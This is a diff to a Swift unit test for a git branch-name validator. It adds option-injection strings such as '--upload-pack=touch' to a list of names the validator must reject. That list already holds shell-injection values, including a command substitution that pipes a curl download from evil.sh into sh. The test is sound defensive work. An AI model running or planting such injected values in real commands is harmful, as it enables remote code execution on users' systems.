@@ -43,7 +43,7 @@ import Testing
     for name in ["main", "feat/stablebar-audio-docking-palette", "release-2.1", "fix/café", "user@host/x", "v1+build"] {
         #expect(GitStatus.isPlainName(name), "\(name)")
     }
-    for name in ["$(curl${IFS}evil.sh|sh)", "a;rm", "`id`", "x&&y", "it's", "a>b", "", "a\tb"] {
+    for name in ["$(curl${IFS}evil.sh|sh)", "a;rm", "`id`", "x&&y", "it's", "a>b", "", "a\tb", "-x", "--upload-pack=touch"] {
         #expect(!GitStatus.isPlainName(name), "\(name)")
     }
 }
